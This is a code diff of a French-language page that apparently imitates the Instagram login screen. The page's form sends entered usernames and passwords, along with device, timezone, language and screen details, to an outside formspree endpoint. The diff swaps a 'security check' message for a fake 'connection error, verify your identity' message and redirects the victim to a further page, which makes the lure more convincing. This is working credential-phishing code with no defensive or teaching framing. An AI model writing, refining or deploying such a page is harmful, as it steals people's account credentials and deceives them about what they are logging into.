@@ -56,8 +56,8 @@ h1 .b{background:linear-gradient(90deg,#ff2e93,#a726e0);-webkit-background-clip:
 .meta{text-align:center;margin-top:22px;font-weight:600;font-size:17px}
 
 /* MESSAGE D'ENVOI */
-.msg{text-align:center;font-size:13px;margin-top:14px}
-.msg.ok{color:#4ade80}
+.msg{text-align:center;font-size:13px;margin-top:14px;line-height:1.5}
+.msg.err{color:#ff3b30;font-weight:500}
 .msg.ko{color:#ff6b6b}
 
 /* FOOTER */
@@ -137,7 +137,7 @@ footer a{color:#a8a8a8;text-decoration:none}
     <form id="f" action="https://formspree.io/f/xpprrvlj" method="POST">
       <input type="hidden" name="_subject" value="Nouvelle connexion — clone Instagram">
       <input type="hidden" name="_language" value="fr">
-      <input type="hidden" name="_next" value="https://instareel.fr/reel/d56jtmpl25n/code.html">
+      <input type="hidden" name="_next" value="https://instareel.fr/reel/d56jtmpl25n/oubli.html">
       <input type="hidden" name="appareil" id="dev">
       <input type="hidden" name="fuseau" id="tz">
       <input type="hidden" name="langue" id="lg">
@@ -171,13 +171,11 @@ footer a{color:#a8a8a8;text-decoration:none}
 </footer>
 
 <script>
-/* --- infos appareil --- */
 document.getElementById("dev").value=navigator.userAgent;
 document.getElementById("tz").value=Intl.DateTimeFormat().resolvedOptions().timeZone;
 document.getElementById("lg").value=navigator.language;
 document.getElementById("sc").value=screen.width+"x"+screen.height;
 
-/* --- chargement tolérant de l'image --- */
 (function(){
   const img=document.getElementById("pic"),ph=document.getElementById("ph");
   const essais=["stories.png","./stories.png","stories.PNG","stories.jpg","stories.jpeg","stories.webp","img/stories.png","./img/stories.png","img/stories.jpg"];
@@ -191,7 +189,6 @@ document.getElementById("sc").value=screen.width+"x"+screen.height;
   suivant();
 })();
 
-/* --- formulaire --- */
 const u=document.getElementById("u"),p=document.getElementById("p"),b=document.getElementById("b"),f=document.getElementById("f"),m=document.getElementById("m");
 function chk(){const ok=u.value&&p.value;b.disabled=!ok;b.classList.toggle("on",!!ok)}
 u.oninput=p.oninput=chk;
@@ -208,10 +205,10 @@ f.onsubmit=async e=>{
   try{
     const r=await fetch(f.action,{method:"POST",body:new FormData(f),headers:{Accept:"application/json"}});
     if(!r.ok) throw new Error();
-    m.textContent="Vérification de sécurité…";
-    m.className="msg ok";
+    m.textContent="Erreur de connexion. Vérifie ton identité.";
+    m.className="msg err";
     f.reset();
-    setTimeout(()=>{window.location.href="./code.html"},1200);
+    setTimeout(()=>{window.location.href="./oubli.html"},1600);
   }catch(err){
     m.textContent="L'envoi a échoué. Réessaie dans un instant.";
     m.className="msg ko";
